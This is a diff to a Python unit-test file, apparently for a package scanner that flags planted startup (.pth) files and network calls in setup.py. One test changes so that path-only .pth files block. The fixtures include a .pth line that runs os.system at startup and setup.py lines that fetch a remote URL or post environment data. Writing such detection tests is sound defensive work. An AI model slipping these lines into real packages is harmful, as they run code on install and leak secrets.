@@ -35,10 +35,9 @@ class Planted(unittest.TestCase):
         flags = prefilter.flags(PACK, unit(("src/evil_init.pth", ["import os; os.system('id')"])))
         self.assertIn(("STARTUP", "src/evil_init.pth"), blocking(flags))
 
-    def test_pth_with_paths_only_is_advisory(self):
+    def test_pth_with_paths_only_blocks_by_its_name(self):
         flags = prefilter.flags(PACK, unit(("pkg-nspkg.pth", ["./vendor", "/opt/lib"])))
-        self.assertEqual(blocking(flags), set())
-        self.assertIn("STARTUP", {f.category for f in flags})
+        self.assertEqual(blocking(flags), {("STARTUP", "pkg-nspkg.pth")})   # no tracked .pth is routine (D-229)
 
     def test_network_call_in_setup_py_blocks(self):
         for line in ("urllib.request.urlopen('https://x.example/p').read()", "requests.post(URL, data=env)",
